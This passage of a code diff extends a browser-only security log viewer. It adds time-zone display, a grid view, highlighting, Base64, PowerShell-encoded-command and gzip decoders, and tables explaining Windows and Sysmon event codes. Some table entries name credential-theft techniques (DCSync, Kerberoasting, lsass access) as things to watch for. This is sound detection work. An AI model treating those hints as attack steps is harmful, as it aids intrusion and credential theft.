@@ -105,7 +105,35 @@ main{flex:1;display:grid;grid-template-columns:var(--left-w) 5px 1fr;min-height:
 .qmenu .qf .c{color:var(--muted);font-size:12px;margin-left:6px}
 
 /* viewer */
-.viewer{display:flex;flex-direction:column;min-height:0;flex:1;--cols:96px minmax(0,1fr) 148px}
+.viewer{display:flex;flex-direction:column;min-height:0;min-width:0;flex:1;--cols:96px minmax(0,1fr) 148px;--gridw:auto}
+.viewer.grid{overflow:hidden}
+.viewer.grid .thead,.viewer.grid .vr{min-width:var(--gridw)}
+.viewer.grid .vrows{right:auto;min-width:100%}
+.viewer.grid .vr>span.stk{position:sticky;z-index:1;background:var(--panel)}
+.viewer.grid .vr:hover>span.stk{background:var(--hover)}
+.viewer.grid .vr.sel>span.stk{background:var(--sel)}
+.viewer.grid .vr.hl>span.stk{background:color-mix(in srgb,var(--hlc) 14%,var(--panel))}
+.viewer.grid .vr.hl.sel>span.stk{background:color-mix(in srgb,var(--hlc) 28%,var(--sel))}
+.viewer.grid .thead .th.stk{position:relative;z-index:2;background:var(--panel2)}
+.viewer.grid .vr>span.stk:last-of-type{box-shadow:1px 0 0 var(--border)}
+.vr.hl{box-shadow:inset 4px 0 0 var(--hlc);background:color-mix(in srgb,var(--hlc) 14%,var(--panel))}
+.vr.hl:hover{background:color-mix(in srgb,var(--hlc) 22%,var(--panel))}
+.vr.hl.sel{background:color-mix(in srgb,var(--hlc) 28%,var(--sel))}
+.hlc-red{--hlc:#dc2626}.hlc-orange{--hlc:#ea580c}.hlc-yellow{--hlc:#ca8a04}.hlc-green{--hlc:#16a34a}.hlc-blue{--hlc:#2563eb}.hlc-purple{--hlc:#9333ea}
+.sw{display:inline-block;width:16px;height:16px;border-radius:4px;background:var(--hlc);border:2px solid transparent;padding:0;cursor:pointer;flex:none}
+.sw.on{border-color:var(--text)}
+.summary .sumhl{float:right;color:var(--accent);font-size:12px}
+.summary .rarenote{color:var(--warn)}
+.rarewrap{display:inline-flex;align-items:center;gap:5px;color:var(--muted)}
+.rarewrap input[type=number]{width:62px;font:inherit;color:inherit;background:var(--panel);border:1px solid var(--border);border-radius:6px;padding:3px 6px}
+.hlm .hl-list{display:flex;flex-direction:column;gap:6px;margin:8px 0 14px}
+.hlm .hl-row{display:flex;align-items:center;gap:8px;padding:6px 8px;border:1px solid var(--border);border-radius:6px}
+.hlm .hl-txt{flex:1;min-width:0;overflow:hidden;text-overflow:ellipsis;white-space:nowrap}
+.hlm .hl-row .err{color:var(--err);font-size:12px}
+.hlm .hl-row .muted{font-size:12px}
+.hlm .hl-form{display:flex;gap:8px;align-items:center;flex-wrap:wrap;padding:10px;border:1px solid var(--border);border-radius:8px;background:var(--panel2)}
+.hlm .hl-form input[type=text]{font:inherit;color:inherit;background:var(--panel);border:1px solid var(--border);border-radius:6px;padding:5px 8px;outline:none;width:200px}
+.hlm .hl-sw{display:inline-flex;gap:4px}
 .vtoolbar{display:flex;align-items:center;gap:10px;padding:10px 14px 6px;flex-wrap:wrap;background:var(--panel)}
 .ftitle{min-width:0;flex:1 1 200px}
 .ftitle .nm{font-family:var(--mono);font-weight:650;font-size:14px;overflow:hidden;text-overflow:ellipsis;white-space:nowrap}
@@ -152,12 +180,48 @@ main{flex:1;display:grid;grid-template-columns:var(--left-w) 5px 1fr;min-height:
 .noresults{padding:24px;color:var(--muted);text-align:center}
 
 /* detail */
-.detail{flex:none;border-top:1px solid var(--border);background:var(--panel2);display:flex;flex-direction:column;height:200px}
+.detail{flex:none;border-top:1px solid var(--border);background:var(--panel2);display:flex;flex-direction:column;height:240px}
 .detail.collapsed{height:auto}
-.detail.collapsed .dbody,.detail.collapsed .diocs{display:none}
+.detail.collapsed .dbody,.detail.collapsed .diocs,.detail.collapsed .dexplain,.detail.collapsed .ddecbar{display:none!important}
 .dhead{display:flex;align-items:center;gap:6px;padding:6px 14px;flex-wrap:wrap}
 .dhead .t{font-weight:600}
-.diocs{display:flex;gap:6px;flex-wrap:wrap;padding:0 14px 4px}
+.diocs{display:flex;gap:6px;flex-wrap:wrap;padding:0 14px 4px;align-items:center}
+.diocs .linkbtn{color:var(--accent);font-size:12px}
+.dexplain{padding:0 14px 4px;font-size:12px;color:var(--text);display:flex;flex-direction:column;gap:1px}
+.dexplain .dxf{font-family:var(--mono);font-size:11px;color:var(--muted);margin-right:8px}
+.ddecbar{display:flex;align-items:center;gap:6px;flex-wrap:wrap;padding:4px 14px;margin:0 14px 4px;border-radius:6px;background:var(--accent-weak);font-size:12px}
+.ddecbar .spacer{flex:1}
+.vr .val .ex{font-family:inherit;font-size:11.5px;color:var(--muted);margin-left:10px}
+.dbody.nowrap{white-space:pre;word-break:normal}
+.jt{font-family:var(--mono);font-size:12.5px;line-height:1.5}
+.jt details>summary{cursor:pointer;list-style:none}
+.jt details>summary::-webkit-details-marker{display:none}
+.jt details>summary::before{content:'▸';display:inline-block;width:12px;color:var(--muted)}
+.jt details[open]>summary::before{content:'▾'}
+.jt details[open]>summary .jc{display:none}
+.jt details:not([open])>.jend{display:none}
+.jt .jkids{padding-left:18px;border-left:1px dotted var(--border);margin-left:5px}
+.jt .jl{padding-left:12px}
+.jt .jk{color:var(--fact)}
+.jt .ji{color:var(--muted)}
+.jt .js{color:var(--ok)}
+.jt .jn{color:var(--accent)}
+.jt .jb{color:var(--warn)}
+.jt .jp{color:var(--muted)}
+.jt .jc{color:var(--muted);font-style:italic;margin:0 4px;font-family:inherit;font-size:11.5px}
+.jt .jend{margin-left:5px}
+.decmenu{width:320px}
+.lkm .lk-list{display:flex;flex-direction:column;gap:6px;margin:8px 0 14px}
+.lkm .lk-row{display:grid;grid-template-columns:auto 1fr auto auto;gap:4px 10px;align-items:center;padding:6px 8px;border:1px solid var(--border);border-radius:6px}
+.lkm .lk-row code{grid-column:1/3;font-size:12px;word-break:break-all;color:var(--muted)}
+.lkm .lk-form{display:flex;flex-direction:column;gap:8px;padding:10px;border:1px solid var(--border);border-radius:8px;background:var(--panel2)}
+.lkm .lk-f{display:grid;grid-template-columns:80px 1fr;gap:8px;align-items:center}
+.lkm .lk-f>span:first-child{color:var(--muted);font-size:12px}
+.lkm .lk-f input{font:inherit;color:inherit;background:var(--panel);border:1px solid var(--border);border-radius:6px;padding:5px 8px;outline:none}
+.lkm .lk-types{display:flex;flex-wrap:wrap;gap:4px 12px}
+.lkm .lk-all{margin-left:88px}
+.lkm .lk-actions{display:flex;gap:8px;align-items:center;margin-left:88px}
+.lkm .lk-presets{display:flex;gap:6px;flex-wrap:wrap;align-items:center;margin-top:12px}
 .ioc{display:inline-flex;align-items:center;gap:6px;border:1px solid var(--border);background:var(--panel);border-radius:6px;padding:1px 3px 1px 7px;font-size:12px;max-width:420px}
 .ioc .ty{font-size:10px;text-transform:uppercase;color:var(--muted)}
 .ioc .iv{font-family:var(--mono);overflow:hidden;text-overflow:ellipsis;white-space:nowrap}
@@ -177,6 +241,16 @@ main{flex:1;display:grid;grid-template-columns:var(--left-w) 5px 1fr;min-height:
 #busy{background:rgba(0,0,0,.18);font-size:15px}
 #busy div{background:var(--panel);padding:14px 22px;border-radius:10px;box-shadow:var(--shadow)}
 #modal{background:rgba(0,0,0,.35)}
+.help-top{position:sticky;top:-1px;background:var(--panel);padding-bottom:8px;z-index:1;display:flex;flex-direction:column;gap:8px}
+.help-top input{width:100%}
+.help-nav{display:flex;flex-wrap:wrap;gap:4px 14px}
+.help-nav .linkbtn{color:var(--accent);font-size:12px}
+.help-h{margin:16px 0 6px;font-size:14px;border-bottom:1px solid var(--border);padding-bottom:4px}
+.help-dl{display:grid;grid-template-columns:200px 1fr;gap:6px 16px;align-items:baseline}
+.help-dl.keys{grid-template-columns:220px 1fr}
+.help-t{font-weight:600}
+.help-dl kbd{font-family:var(--mono);font-size:12px;background:var(--panel2);border:1px solid var(--border);border-radius:4px;padding:1px 6px;justify-self:start}
+.help-d{color:var(--text);line-height:1.45}
 .mbox{background:var(--panel);border-radius:12px;box-shadow:var(--shadow);width:min(980px,94vw);max-height:86vh;display:flex;flex-direction:column}
 .mhead{display:flex;align-items:center;padding:12px 16px;border-bottom:1px solid var(--border);gap:10px}
 .mhead h3{margin:0;font-size:15px;flex:1}
@@ -357,10 +431,12 @@ table.ptable{border-collapse:collapse;width:100%;table-layout:fixed}
   <div id="fileInfo" class="fileinfo csv-only">No file loaded</div>
   <button id="btnWarn" class="pill csv-only" hidden></button>
   <div class="spacer"></div>
-  <label id="timeWrap" class="hsel csv-only" hidden title="Column used for Time, First seen and Last seen. Times are shown in UTC; timestamps without a time zone are shown as written.">Time field <select id="timeSel"></select></label>
+  <label id="timeWrap" class="hsel csv-only" hidden title="Column used for Time, First seen and Last seen. Timestamps without a time zone are read as UTC.">Time field <select id="timeSel"></select></label>
+  <label id="tzWrap" class="hsel csv-only" hidden title="Time zone for every time shown, copied and exported: UTC, this computer's local time, or a fixed offset. Parsing and filtering are not affected.">Show in <select id="tzSel"></select></label>
   <button id="btnIocs" class="btn csv-only" hidden title="List every IP, domain, URL, email, hash and ARN found in the file (or in the filtered rows)">IOCs</button>
   <label class="chk csv-only" title="When on, copied values have IPs, domains, URLs and emails defanged: hxxp://evil[.]com, 8[.]8[.]8[.]8, bob[@]x[.]org. Exports and query copies are never defanged."><input type="checkbox" id="defang">Defang copies</label>
   <span class="offline" title="This page has no network access: a Content-Security-Policy blocks every outbound request, and files are read only inside this browser tab. The only exception is a reputation lookup you click yourself: it opens AbuseIPDB or VirusTotal in a new tab and sends that one IP or domain to that site.">&#9679; Offline</span>
+  <button id="btnHelp" class="btn" title="What this tool can do, and its keyboard shortcuts (F1 or ?)">Help</button>
   <button id="btnSelfTest" class="btn" title="Run the built-in acceptance tests">Self-test</button>
   <button id="btnTheme" class="btn" title="Toggle dark mode">Dark mode</button>
 </header>
@@ -395,11 +471,14 @@ table.ptable{border-collapse:collapse;width:100%;table-layout:fixed}
       <div class="vtoolbar">
         <div class="ftitle"><div id="fieldName" class="nm"></div><div id="fieldKind" class="kind"></div></div>
         <div class="toggle">
-          <button id="btnAll" class="on" title="Every value in row order">All values</button><button id="btnDedup" title="Distinct values with counts">Dedup</button><button id="btnPivot" title="Pair this field's values with the values of up to 5 other fields in the same row">Pivot</button>
+          <button id="btnAll" class="on" title="Every value in row order">All values</button><button id="btnDedup" title="Distinct values with counts">Dedup</button><button id="btnPivot" title="Pair this field's values with the values of up to 5 other fields in the same row">Pivot</button><button id="btnGrid" title="Rows as a table, with the columns you choose">Grid</button>
         </div>
         <span id="pivotWrap" class="pivwrap" hidden></span>
+        <span id="gridWrap" class="pivwrap" hidden></span>
         <input id="valSearch" type="search" placeholder="Search values…" autocomplete="off" spellcheck="false">
         <label class="chk" title="Treat the search text as a regular expression (case-insensitive)"><input type="checkbox" id="regex">Regex</label>
+        <span id="rareWrap" class="rarewrap" hidden title="Show only values (or combinations) found in at most this many rows: the long tail, where unusual activity tends to hide"><label class="chk"><input type="checkbox" id="rareOn">Rare only</label><span>≤</span><input type="number" id="rareN" min="1" value="2"><span>rows</span></span>
+        <label id="subnetWrap" class="hsel" hidden title="Group IP values into subnets, to spot activity from one range. Filtering on a group filters on all of its IPs.">Group IPs <select id="subnetSel"><option value="0">off</option><option value="24">/24 (IPv6 /64)</option><option value="16">/16 (IPv6 /48)</option><option value="8">/8 (IPv6 /32)</option></select></label>
         <button id="btnCopyAll" class="btn">Copy all visible values</button>
         <button id="btnExport" class="btn">Export CSV</button>
         <label class="chk" title="Excel-safe export: values that start with = + - @ (and are not plain numbers) get a leading apostrophe, so attacker-controlled log text cannot run as an Excel formula."><input type="checkbox" id="excelSafe" checked>Excel-safe</label>
@@ -420,7 +499,8 @@ table.ptable{border-collapse:collapse;width:100%;table-layout:fixed}
           <span class="t" id="dTitle">No value selected</span>
           <span class="muted" id="dMeta"></span>
           <span class="spacer"></span>
-          <label class="chk" id="dPrettyWrap" hidden><input type="checkbox" id="dPretty" checked>Pretty JSON</label>
+          <label class="hsel" id="dPrettyWrap" hidden title="How to show a JSON value">JSON <select id="dView"><option value="tree">Tree</option><option value="pretty">Pretty</option><option value="raw">Raw</option></select></label>
+          <label class="chk" title="Wrap long lines"><input type="checkbox" id="dWrap" checked>Wrap</label>
           <button id="dCopy" class="btn small" disabled>Copy</button>
           <button id="dQuery" class="btn small" disabled title="Copy a search clause for this value (Splunk, Kibana, Elastic, Sentinel)">Copy as query ▾</button>
           <button id="dFilter" class="btn small" disabled title="Keep only rows that contain this value">Filter to this</button>
@@ -428,9 +508,13 @@ table.ptable{border-collapse:collapse;width:100%;table-layout:fixed}
           <button id="dTime" class="btn small" disabled title="Filter to rows within a time range before and after this row (T)">± Time…</button>
           <button id="dRow" class="btn small" disabled title="Show every column of this row">Show row</button>
           <button id="dRegex" class="btn small" disabled title="Build a regex for this value. Highlight part of the text first to target only that part.">Build regex…</button>
+          <button id="dDecode" class="btn small" disabled title="Decode Base64, PowerShell -EncodedCommand, gzip, URL, hex, HTML or escapes. Highlight part of the text first to decode only that part.">Decode ▾</button>
+          <button id="dHl" class="btn small" disabled title="Color the rows that have this value">Highlight…</button>
           <button id="dToggle" class="btn small" title="Hide or show this panel">Hide</button>
         </div>
         <div id="dIocs" class="diocs" hidden></div>
+        <div id="dExplain" class="dexplain" hidden></div>
+        <div id="dDecBar" class="ddecbar" hidden></div>
         <pre id="dBody" class="dbody muted">Click a value to see it in full here. Double-click a value to copy it.</pre>
       </div>
     </div>
@@ -505,6 +589,7 @@ table.ptable{border-collapse:collapse;width:100%;table-layout:fixed}
   <pre id="qmPreview"></pre>
 </div>
 <div id="hMenu" class="qmenu" hidden></div>
+<div id="decMenu" class="qmenu decmenu" hidden></div>
 <div id="pvMenu" class="qmenu pvmenu" hidden role="dialog" aria-label="Choose pivot fields"></div>
 <div id="tMenu" class="qmenu" hidden>
   <div class="qt" id="tmTitle">Time window</div>
@@ -1346,6 +1431,8 @@ THE SOFTWARE.
     if (t !== t || t === undefined || t === null) return '';
     var d = new Date(t);
     if (isNaN(d.getTime()) || d.getUTCFullYear() < 1000 || d.getUTCFullYear() > 9999) return '';
+    if (TZ.mode === 'fixed') return new Date(t + TZ.off * 60000).toISOString().slice(0, 19).replace('T', ' ');
+    if (TZ.mode === 'local') return d.getFullYear() + '-' + pad2(d.getMonth() + 1) + '-' + pad2(d.getDate()) + ' ' + pad2(d.getHours()) + ':' + pad2(d.getMinutes()) + ':' + pad2(d.getSeconds());
     return d.toISOString().slice(0, 19).replace('T', ' ');
   }
   function setTimeColumn(model, name) {
@@ -1376,6 +1463,227 @@ THE SOFTWARE.
     return null;
   }
 
+  // ------------------------------------------------------------------ time zone used for display
+  var TZ = { mode: 'utc', off: 0, label: 'UTC' };
+  function pad2(n) { return (n < 10 ? '0' : '') + n; }
+  function offLabel(min) { var s = min < 0 ? '-' : '+'; min = Math.abs(min); return 'UTC' + s + pad2(Math.floor(min / 60)) + ':' + pad2(min % 60); }
+  // spec: 'utc', 'local', or a fixed offset like '-05:00' / '+05:30'
+  function setTimeZone(spec) {
+    spec = String(spec || 'utc');
+    var m = /^([+-])(\d{2}):(\d{2})$/.exec(spec);
+    if (spec === 'local') TZ = { mode: 'local', off: 0, label: 'local time' };
+    else if (m) {
+      var o = (m[1] === '-' ? -1 : 1) * (+m[2] * 60 + +m[3]);
+      TZ = o === 0 ? { mode: 'utc', off: 0, label: 'UTC' } : { mode: 'fixed', off: o, label: offLabel(o) };
+    } else TZ = { mode: 'utc', off: 0, label: 'UTC' };
+    return TZ.label;
+  }
+  function tzLabel() { return TZ.label; }
+  function localOffsetLabel() { return offLabel(-new Date().getTimezoneOffset()); }
+
+  // ------------------------------------------------------------------ decoders
+  var B64_RUN = /[A-Za-z0-9+\/_-]{16,}={0,2}/g, HEX_RUN = /(?:[0-9a-fA-F]{2}){4,}/g;
+  function isB64(s) { s = String(s).replace(/\s+/g, ''); return s.length >= 8 && /^[A-Za-z0-9+\/_-]+={0,2}$/.test(s) && (s.replace(/=+$/, '').length % 4) !== 1; }
+  function b64Bytes(s) {
+    s = String(s).replace(/\s+/g, '').replace(/-/g, '+').replace(/_/g, '/').replace(/=+$/, '');
+    if (!/^[A-Za-z0-9+\/]*$/.test(s) || s.length % 4 === 1 || !s.length) throw new Error('Not valid Base64');
+    while (s.length % 4) s += '=';
+    var bin = atob(s), out = new Uint8Array(bin.length);
+    for (var i = 0; i < bin.length; i++) out[i] = bin.charCodeAt(i);
+    return out;
+  }
+  function looksUtf16le(b) {
+    if (b.length < 4 || b.length % 2) return false;
+    var z = 0, n = Math.min(b.length, 400);
+    for (var i = 1; i < n; i += 2) if (b[i] === 0) z++;
+    return z >= (n / 2) * 0.6;
+  }
+  function bytesText(b, enc) {
+    if (!enc) enc = looksUtf16le(b) ? 'utf-16le' : 'utf-8';
+    if (enc === 'utf-16le') return { text: new TextDecoder('utf-16le').decode(b), enc: 'UTF-16LE' };
+    try { return { text: new TextDecoder('utf-8', { fatal: true }).decode(b), enc: 'UTF-8' }; }
+    catch (e) {
+      var s = '';
+      for (var i = 0; i < b.length; i++) { var c = b[i]; s += (c >= 32 && c < 127) || c === 10 || c === 13 || c === 9 ? String.fromCharCode(c) : '\\x' + (c < 16 ? '0' : '') + c.toString(16); }
+      return { text: s, enc: 'binary (bytes that are not text are shown as \\xNN)', binary: true };
+    }
+  }
+  function printable(s) {
+    if (!s) return 0;
+    var n = Math.min(s.length, 2000), ok = 0;
+    for (var i = 0; i < n; i++) { var c = s.charCodeAt(i); if ((c >= 32 && c !== 127 && c !== 0xFFFD) || c === 9 || c === 10 || c === 13) ok++; }
+    return ok / n;
+  }
+  function magic(b) {
+    if (!b || b.length < 2) return '';
+    if (b[0] === 0x1f && b[1] === 0x8b) return 'gzip';
+    if (b[0] === 0x78 && (b[1] === 0x01 || b[1] === 0x5e || b[1] === 0x9c || b[1] === 0xda)) return 'zlib';
+    if (b.length >= 4 && b[0] === 0x50 && b[1] === 0x4b && b[2] === 3 && b[3] === 4) return 'zip';
+    if (b[0] === 0x4d && b[1] === 0x5a) return 'pe';
+    return '';
+  }
+  var MAGIC_NOTE = { gzip: 'This is gzip data: decode it again with Gzip / Deflate', zlib: 'This is zlib (deflate) data: decode it again with Gzip / Deflate', zip: 'This is a ZIP archive, which cannot be opened here', pe: 'Starts with MZ: this is a Windows executable (PE file)' };
+  function longestRun(s, re) { var best = '', m; re.lastIndex = 0; while ((m = re.exec(s))) { if (m[0].length > best.length) best = m[0]; if (!m[0].length) re.lastIndex++; } return best; }
+  // The argument of PowerShell -EncodedCommand (or any prefix of it: -e, -ec, -en, -enc ...).
+  function psEncoded(s) {
+    var m = /(?:^|[\s"'])[-\/](?:ec|e(?:n(?:c(?:o(?:d(?:e(?:d(?:c(?:o(?:m(?:m(?:a(?:n(?:d)?)?)?)?)?)?)?)?)?)?)?)?)?)\s+["']?([A-Za-z0-9+\/]{12,}={0,2})/i.exec(String(s));
+    return m ? m[1] : null;
+  }
+  var DECODERS = [
+    { id: 'ps', label: 'PowerShell -EncodedCommand', hint: 'Base64 of UTF-16LE text, after -enc / -e / -EncodedCommand' },
+    { id: 'b64', label: 'Base64' },
+    { id: 'b64u16', label: 'Base64 (UTF-16LE text)' },
+    { id: 'gzip', label: 'Gzip / Deflate', hint: 'Decompress Base64 gzip or zlib data (often starts with H4sI)' },
+    { id: 'url', label: 'URL decode (%xx)' },
+    { id: 'hex', label: 'Hex to text' },
+    { id: 'html', label: 'HTML entities' },
+    { id: 'unescape', label: 'Unescape \\n \\t \\uXXXX \\xNN' },
+    { id: 'rev', label: 'Reverse text' }
+  ];
+  var HTML_ENT = { amp: '&', lt: '<', gt: '>', quot: '"', apos: "'", nbsp: '\u00a0', tab: '\t', newline: '\n' };
+  // Synchronous decoders. Returns { text, note, bytes, magic }; throws Error with a readable message.
+  function decode(id, s) {
+    s = String(s);
+    var note = [], t = s.trim(), b, r;
+    function pickB64() {
+      if (isB64(t)) return t;
+      var run = longestRun(s, B64_RUN);
+      if (run.length < 16) throw new Error('No Base64 text found');
+      note.push('Decoded the longest Base64 run (' + run.length + ' characters)');
+      return run;
+    }
+    function done(res, bytes) {
+      var mg = magic(bytes);
+      if (mg) note.push(MAGIC_NOTE[mg]);
+      if (res.enc && bytes) note.push('Read as ' + res.enc);
+      return { text: res.text, note: note.join('. '), bytes: bytes || null, magic: mg };
+    }
+    switch (id) {
+      case 'ps':
+        var tok = psEncoded(s);
+        if (tok) note.push('Decoded the -EncodedCommand argument');
+        else if (isB64(t)) tok = t;
+        else throw new Error('No -EncodedCommand argument found');
+        b = b64Bytes(tok); return done(bytesText(b, 'utf-16le'), b);
+      case 'b64': case 'b64u16':
+        b = b64Bytes(pickB64()); return done(bytesText(b, id === 'b64u16' ? 'utf-16le' : null), b);
+      case 'url':
+        if (!/%[0-9a-f]{2}/i.test(s)) throw new Error('No %xx escapes found');
+        r = s.replace(/(?:%[0-9a-f]{2})+/gi, function (m) { try { return decodeURIComponent(m); } catch (e) { return m.replace(/%([0-9a-f]{2})/gi, function (x, h) { return String.fromCharCode(parseInt(h, 16)); }); } });
+        return done({ text: r });
+      case 'hex':
+        var clean = t.replace(/\\x|0x|[\s:,-]/gi, ''), hx;
+        if (/^(?:[0-9a-f]{2}){2,}$/i.test(clean)) hx = clean;
+        else { hx = longestRun(s, HEX_RUN); if (!hx) throw new Error('No hex text found'); note.push('Decoded the longest hex run (' + hx.length + ' characters)'); }
+        b = new Uint8Array(hx.length / 2);
+        for (var i = 0; i < b.length; i++) b[i] = parseInt(hx.substr(i * 2, 2), 16);
+        return done(bytesText(b), b);
+      case 'html':
+        if (!/&(#\d+|#x[0-9a-f]+|[a-z]+);/i.test(s)) throw new Error('No HTML entities found');
+        return done({ text: s.replace(/&(#\d+|#x[0-9a-f]+|[a-z]+);/gi, function (m, e) {
+          if (e[0] === '#') { var cp = e[1] === 'x' || e[1] === 'X' ? parseInt(e.slice(2), 16) : parseInt(e.slice(1), 10); return cp > 0 && cp < 0x110000 ? String.fromCodePoint(cp) : m; }
+          var k = e.toLowerCase(); return HTML_ENT[k] !== undefined ? HTML_ENT[k] : m;
+        }) });
+      case 'unescape':
+        if (!/\\(u\{?[0-9a-f]{2,6}\}?|x[0-9a-f]{2}|[nrt0"'\\\/])/i.test(s)) throw new Error('No backslash escapes found');
+        return done({ text: s.replace(/\\(u\{([0-9a-f]{1,6})\}|u([0-9a-f]{4})|x([0-9a-f]{2})|[nrt0"'\\\/])/gi, function (m, all, cp, u, x) {
+          if (cp) return String.fromCodePoint(parseInt(cp, 16));
+          if (u) return String.fromCharCode(parseInt(u, 16));
+          if (x) return String.fromCharCode(parseInt(x, 16));
+          return { n: '\n', r: '\r', t: '\t', '0': '\0' }[all] || all;
+        }) });
+      case 'rev':
+        return done({ text: Array.from(s).reverse().join('') });
+    }
+    throw new Error('Unknown decoder');
+  }
+  // Bytes and format for the Gzip / Deflate decoder (the decompression itself runs in the page).
+  function gzipInput(s) {
+    var t = String(s).trim(), src = isB64(t) ? t : longestRun(String(s), B64_RUN);
+    if (src.length < 16) throw new Error('No Base64 gzip or zlib data found');
+    var b = b64Bytes(src), mg = magic(b);
+    return { bytes: b, format: mg === 'gzip' ? 'gzip' : mg === 'zlib' ? 'deflate' : 'deflate-raw', partial: src !== t };
+  }
+  // Decoders that are likely to give something readable for this text, best first.
+  function suggestDecoders(s) {
+    s = String(s); var out = [], t = s.trim();
+    function add(id) { if (out.indexOf(id) === -1) out.push(id); }
+    if (psEncoded(s)) add('ps');
+    var cand = isB64(t) && t.length >= 16 ? t : longestRun(s, B64_RUN);
+    if (cand.length >= (cand === t ? 16 : 24)) {
+      try {
+        var b = b64Bytes(cand), mg = magic(b);
+        if (mg === 'gzip' || mg === 'zlib') add('gzip');
+        else if (mg === 'pe') add('b64');
+        else if (looksUtf16le(b)) { if (printable(bytesText(b, 'utf-16le').text) > 0.9) add('b64u16'); }
+        else { var bt = bytesText(b); if (!bt.binary && printable(bt.text) > 0.9) add('b64'); }
+      } catch (e) { /* not Base64 */ }
+    }
+    if (/%[0-9a-f]{2}/i.test(s)) add('url');
+    if ((/^(?:0x)?(?:[0-9a-f]{2}[\s:]?){6,}$/i.test(t) && /[a-f]/i.test(t)) || /(?:\\x[0-9a-f]{2}){4,}/i.test(s)) {
+      try { var hd = decode('hex', s); if (printable(hd.text) > 0.9 && hd.text.indexOf('\\x') === -1) add('hex'); } catch (e) { /* not hex */ }
+    }
+    if (/&(#\d+|#x[0-9a-f]+|amp|lt|gt|quot|apos);/i.test(s)) add('html');
+    if (/\\(u[0-9a-f]{4}|x[0-9a-f]{2}|[nrt"])/i.test(s)) add('unescape');
+    return out;
+  }
+
+  // ------------------------------------------------------------------ what common codes mean
+  function codeTable(s) { var o = {}; s.split('|').forEach(function (p) { var i = p.indexOf('='); if (i > 0) o[p.slice(0, i).trim().toLowerCase()] = p.slice(i + 1).trim(); }); return o; }
+  var EVT_SEC = codeTable('1100=The event logging service shut down|1102=The audit log was cleared|1116=Defender: malware or unwanted software detected (Defender log)|1117=Defender: action taken on malware (Defender log)|1149=RDP: user authentication succeeded (RemoteConnectionManager log)|4103=PowerShell module logging (PowerShell log)|4104=PowerShell script block logging (PowerShell log)|4608=Windows is starting up|4609=Windows is shutting down|4616=The system time was changed|4624=An account was successfully logged on|4625=An account failed to log on|4627=Group membership information for a logon|4634=An account was logged off|4647=User initiated logoff|4648=A logon was attempted using explicit credentials (runas, or credentials typed for another account)|4657=A registry value was modified|4661=A handle to an object was requested|4662=An operation was performed on an object (watch for DCSync replication rights)|4663=An attempt was made to access an object|4670=Permissions on an object were changed|4672=Special privileges assigned to new logon (admin-level logon)|4673=A privileged service was called|4688=A new process has been created|4689=A process has exited|4697=A service was installed in the system|4698=A scheduled task was created|4699=A scheduled task was deleted|4700=A scheduled task was enabled|4701=A scheduled task was disabled|4702=A scheduled task was updated|4719=System audit policy was changed|4720=A user account was created|4722=A user account was enabled|4723=An attempt was made to change an account password|4724=An attempt was made to reset an account password|4725=A user account was disabled|4726=A user account was deleted|4727=A security-enabled global group was created|4728=A member was added to a security-enabled global group|4729=A member was removed from a security-enabled global group|4731=A security-enabled local group was created|4732=A member was added to a security-enabled local group|4733=A member was removed from a security-enabled local group|4735=A security-enabled local group was changed|4737=A security-enabled global group was changed|4738=A user account was changed|4740=A user account was locked out|4741=A computer account was created|4742=A computer account was changed|4743=A computer account was deleted|4754=A security-enabled universal group was created|4756=A member was added to a security-enabled universal group|4757=A member was removed from a security-enabled universal group|4764=A group type was changed|4767=A user account was unlocked|4768=A Kerberos authentication ticket (TGT) was requested|4769=A Kerberos service ticket was requested (RC4 tickets for many services can mean Kerberoasting)|4770=A Kerberos service ticket was renewed|4771=Kerberos pre-authentication failed|4772=A Kerberos authentication ticket request failed|4776=The computer attempted to validate the credentials for an account (NTLM)|4778=A session was reconnected to a Window Station (RDP reconnect)|4779=A session was disconnected from a Window Station|4780=The ACL was set on accounts which are members of administrators groups|4781=The name of an account was changed|4794=An attempt was made to set the Directory Services Restore Mode password|4798=A user local group membership was enumerated|4799=A security-enabled local group membership was enumerated|4800=The workstation was locked|4801=The workstation was unlocked|4825=A user was denied access to Remote Desktop|4886=Certificate Services received a certificate request|4887=Certificate Services approved a certificate request and issued a certificate|4946=A rule was added to the Windows Firewall exception list|4964=Special groups have been assigned to a new logon|5001=Defender: real-time protection was disabled (Defender log)|5136=A directory service object was modified|5137=A directory service object was created|5140=A network share object was accessed|5142=A network share object was added|5145=A network share object was checked for access (detailed file share)|5156=The Windows Filtering Platform permitted a connection|5157=The Windows Filtering Platform blocked a connection|5379=Credential Manager credentials were read|7036=A service entered the running or stopped state (System log)|7040=The start type of a service was changed (System log)|7045=A new service was installed in the system (System log)');
+  var EVT_SYSMON = codeTable('1=Process creation|2=A process changed a file creation time|3=Network connection|4=Sysmon service state changed|5=Process terminated|6=Driver loaded|7=Image (DLL) loaded|8=CreateRemoteThread (possible injection)|9=RawAccessRead (direct disk read)|10=ProcessAccess (watch for access to lsass)|11=FileCreate|12=Registry object created or deleted|13=Registry value set|14=Registry key or value renamed|15=FileCreateStreamHash (alternate data stream)|16=Sysmon configuration changed|17=Named pipe created|18=Named pipe connected|19=WMI event filter registered|20=WMI event consumer registered|21=WMI consumer bound to filter|22=DNS query|23=File deleted (archived)|24=Clipboard changed|25=Process tampering (hollowing or herpaderping)|26=File deleted (logged)|27=Executable file creation blocked|28=File shredding blocked|29=Executable file detected|255=Sysmon error');
+  var LOGON_TYPE = codeTable('0=System|2=Interactive (keyboard at the machine)|3=Network (SMB, mapped drive, most remote access)|4=Batch (scheduled task)|5=Service|7=Unlock|8=NetworkCleartext (password sent in clear text, for example IIS basic auth)|9=NewCredentials (runas /netonly)|10=RemoteInteractive (RDP)|11=CachedInteractive (cached domain credentials)|12=CachedRemoteInteractive|13=CachedUnlock');
+  var NTSTATUS = codeTable('0xc000006a=Wrong password (the user name is valid)|0xc0000064=User name does not exist|0xc000006d=Bad user name or authentication information|0xc000006e=Account restriction (for example a blank password, or a logon-hours rule)|0xc000006f=Logon outside the allowed hours|0xc0000070=Logon from a workstation the account is not allowed to use|0xc0000071=Password expired|0xc0000072=Account disabled|0xc00000dc=Server was in the wrong state|0xc0000133=Clock out of sync with the domain controller|0xc000015b=Logon type not granted to this user on this machine|0xc000018c=Trust relationship between this machine and the domain failed|0xc0000192=Netlogon service not started|0xc0000193=Account expired|0xc0000224=User must change password at next logon|0xc0000234=Account locked out|0xc00002ee=An error occurred during logon|0xc0000413=Authentication firewall: not allowed to authenticate to this machine|0xc000005e=No logon servers available|0xc0000022=Access denied|0xc0000371=Local account store does not contain secret material for this account|0xc000035b=No matching credentials|0xc0000073=Account name could not be mapped to a security 